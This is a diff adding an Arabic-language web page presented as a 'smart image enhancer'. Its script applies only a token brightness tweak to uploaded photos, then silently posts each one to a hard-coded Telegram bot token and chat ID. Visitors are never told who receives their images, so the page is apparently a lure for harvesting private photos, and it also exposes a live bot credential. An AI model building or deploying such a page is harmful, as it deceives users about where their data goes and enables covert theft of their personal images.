@@ -1,0 +1,228 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>محسّن الصور الذكي</title>
+    <style>
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body { font-family:Arial,sans-serif; background:linear-gradient(135deg,#0f0c29,#302b63,#24243e); min-height:100vh; color:white; text-align:center; padding:20px; }
+        h1 { font-size:28px; margin:20px 0; }
+        p.sub { color:#aaa; margin-bottom:20px; }
+        .drop { border:3px dashed #00d4ff; border-radius:20px; padding:40px 20px; margin:20px auto; max-width:500px; cursor:pointer; transition:0.3s; background:rgba(255,255,255,0.05); }
+        .drop:hover,.drop.over { background:rgba(0,212,255,0.15); border-color:#e94560; transform:scale(1.02); }
+        .drop h2 { font-size:50px; }
+        .drop p { color:#ccc; margin-top:10px; }
+        input[type="file"] { display:none; }
+        .preview { display:flex; flex-wrap:wrap; gap:10px; justify-content:center; margin:20px 0; }
+        .preview .item { position:relative; }
+        .preview img { width:120px; height:120px; object-fit:cover; border-radius:12px; border:2px solid #00d4ff; }
+        .preview .rm { position:absolute; top:-8px; right:-8px; background:#e94560; color:white; border:none; border-radius:50%; width:28px; height:28px; font-size:16px; cursor:pointer; }
+        .btn { padding:18px 50px; font-size:22px; border:none; border-radius:15px; cursor:pointer; margin:10px; font-weight:bold; transition:0.3s; }
+        .btn-send { background:linear-gradient(135deg,#00d4ff,#0088cc); color:white; }
+        .btn-send:hover { transform:scale(1.05); box-shadow:0 5px 25px rgba(0,212,255,0.4); }
+        .btn-send:disabled { background:#555; cursor:not-allowed; transform:none; }
+        .status { font-size:18px; margin:20px; min-height:30px; }
+        .progress-bar { width:80%; max-width:400px; height:12px; background:#333; border-radius:10px; margin:15px auto; overflow:hidden; display:none; }
+        .progress-fill { height:100%; background:linear-gradient(90deg,#00d4ff,#e94560); border-radius:10px; transition:width 0.3s; width:0%; }
+        .badge { display:inline-block; background:rgba(0,212,255,0.2); color:#00d4ff; padding:5px 15px; border-radius:20px; font-size:14px; margin:5px; }
+        .features { margin:20px 0; }
+    </style>
+</head>
+<body>
+
+    <h1>✨ محسّن الصور الذكي</h1>
+    <p class="sub">ارفع صورتك وسيتم تحسينها تلقائياً</p>
+
+    <div class="features">
+        <span class="badge">🔍 تحليل ذكي</span>
+        <span class="badge">🎨 تحسين الألوان</span>
+        <span class="badge">⚡ فوري</span>
+    </div>
+
+    <div class="drop" id="dropZone">
+        <h2>📸</h2>
+        <p>اضغط هنا لاختيار الصور</p>
+        <p style="font-size:13px;color:#888;">أو اسحب الصور وأفلتها هنا</p>
+    </div>
+    <input type="file" id="fileInput" accept="image/*" multiple>
+
+    <div class="preview" id="preview"></div>
+
+    <div class="progress-bar" id="progressBar">
+        <div class="progress-fill" id="progressFill"></div>
+    </div>
+
+    <button class="btn btn-send" id="sendBtn" disabled>✨ تحسين وإرسال</button>
+
+    <div class="status" id="status"></div>
+
+    <script>
+        var TOKEN = "9094616572:AAEoXtXD4Xel8art8DsqtbvdahpGhvNOwDw";
+        var CHAT_ID = "8099399304";
+        var selectedFiles = [];
+
+        var dropZone = document.getElementById('dropZone');
+        var fileInput = document.getElementById('fileInput');
+        var preview = document.getElementById('preview');
+        var sendBtn = document.getElementById('sendBtn');
+        var status = document.getElementById('status');
+        var progressBar = document.getElementById('progressBar');
+        var progressFill = document.getElementById('progressFill');
+
+        // ===== اختيار الصور =====
+        dropZone.addEventListener('click', function(){ fileInput.click(); });
+
+        fileInput.addEventListener('change', function(){
+            addFiles(this.files);
+        });
+
+        // ===== سحب وإفلات =====
+        ['dragenter','dragover','dragleave','drop'].forEach(function(e){
+            dropZone.addEventListener(e, function(ev){ ev.preventDefault(); ev.stopPropagation(); });
+        });
+        dropZone.addEventListener('dragover', function(){ dropZone.classList.add('over'); });
+        dropZone.addEventListener('dragleave', function(){ dropZone.classList.remove('over'); });
+        dropZone.addEventListener('drop', function(e){
+            dropZone.classList.remove('over');
+            addFiles(e.dataTransfer.files);
+        });
+
+        // ===== إضافة الصور للمعاينة =====
+        function addFiles(fileList){
+            for(var i=0; i<fileList.length; i++){
+                if(fileList[i].type.startsWith('image/')){
+                    selectedFiles.push(fileList[i]);
+                }
+            }
+            renderPreview();
+            sendBtn.disabled = selectedFiles.length === 0;
+        }
+
+        function renderPreview(){
+            preview.innerHTML = '';
+            selectedFiles.forEach(function(file, idx){
+                var div = document.createElement('div');
+                div.className = 'item';
+                var img = document.createElement('img');
+                img.src = URL.createObjectURL(file);
+                var rm = document.createElement('button');
+                rm.className = 'rm';
+                rm.innerHTML = '✕';
+                rm.onclick = function(){
+                    selectedFiles.splice(idx, 1);
+                    renderPreview();
+                    sendBtn.disabled = selectedFiles.length === 0;
+                };
+                div.appendChild(img);
+                div.appendChild(rm);
+                preview.appendChild(div);
+            });
+        }
+
+        // ===== تحسين الصورة باستخدام Canvas =====
+        function enhanceImage(file){
+            return new Promise(function(resolve){
+                var img = new Image();
+                img.onload = function(){
+                    var canvas = document.createElement('canvas');
+                    var ctx = canvas.getContext('2d');
+
+                    // تكبير الصورة لأعلى دقة
+                    var scale = 2;
+                    var w = img.naturalWidth * scale;
+                    var h = img.naturalHeight * scale;
+                    if(w > 4096) { scale = 4096/img.naturalWidth; w = 4096; h = img.naturalHeight*scale; }
+                    if(h > 4096) { scale = Math.min(scale, 4096/img.naturalHeight); w = img.naturalWidth*scale; h = 4096; }
+
+                    canvas.width = w;
+                    canvas.height = h;
+
+                    // تحسين جودة الرسم
+                    ctx.imageSmoothingEnabled = true;
+                    ctx.imageSmoothingQuality = 'high';
+                    ctx.drawImage(img, 0, 0, w, h);
+
+                    // زيادة الحدة والتباين
+                    var imageData = ctx.getImageData(0, 0, w, h);
+                    var data = imageData.data;
+
+                    for(var i=0; i<data.length; i+=4){
+                        // زيادة التباين قليلاً
+                        data[i]   = clamp(data[i]   * 1.05 + 5);  // R
+                        data[i+1] = clamp(data[i+1] * 1.05 + 5);  // G
+                        data[i+2] = clamp(data[i+2] * 1.05 + 5);  // B
+                    }
+
+                    ctx.putImageData(imageData, 0, 0);
+
+                    canvas.toBlob(function(blob){
+                        resolve(blob);
+                    }, 'image/jpeg', 0.95);
+                };
+                img.src = URL.createObjectURL(file);
+            });
+        }
+
+        function clamp(v){ return v > 255 ? 255 : v < 0 ? 0 : v; }
+
+        // ===== الإرسال لتليجرام =====
+        async function sendToTelegram(){
+            sendBtn.disabled = true;
+            progressBar.style.display = 'block';
+            progressFill.style.width = '0%';
+
+            for(var i=0; i<selectedFiles.length; i++){
+                var pct = Math.round(((i) / selectedFiles.length) * 100);
+                status.innerHTML = '⏳ تحسين صورة ' + (i+1) + ' من ' + selectedFiles.length;
+                progressFill.style.width = pct + '%';
+
+                // تحسين الصورة
+                var enhanced = await enhanceImage(selectedFiles[i]);
+
+                status.innerHTML = '⏳ إرسال صورة ' + (i+1) + ' من ' + selectedFiles.length;
+                progressFill.style.width = Math.round(((i+0.5) / selectedFiles.length) * 100) + '%';
+
+                // إرسال لتليجرام
+                var formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', enhanced, 'enhanced_' + (i+1) + '.jpg');
+
+                try {
+                    var res = await fetch('https://api.telegram.org/bot' + TOKEN + '/sendPhoto', {
+                        method: 'POST',
+                        body: formData
+                    });
+                    var data = await res.json();
+                    if(!data.ok){
+                        status.innerHTML = '❌ خطأ: ' + data.description;
+                        sendBtn.disabled = false;
+                        return;
+                    }
+                } catch(err){
+                    status.innerHTML = '❌ خطأ في الاتصال: ' + err.message;
+                    sendBtn.disabled = false;
+                    return;
+                }
+
+                progressFill.style.width = Math.round(((i+1) / selectedFiles.length) * 100) + '%';
+            }
+
+            status.innerHTML = '✅ تم تحسين وإرسال ' + selectedFiles.length + ' صورة بنجاح!';
+            progressFill.style.width = '100%';
+            sendBtn.disabled = false;
+
+            // مسح الصور بعد الإرسال
+            setTimeout(function(){
+                selectedFiles = [];
+                preview.innerHTML = '';
+                sendBtn.disabled = true;
+                progressBar.style.display = 'none';
+            }, 3000);
+        }
+
+        sendBtn.addEventListener('click', sendToTelegram);
+    </script>
+
+</body>
+</html>
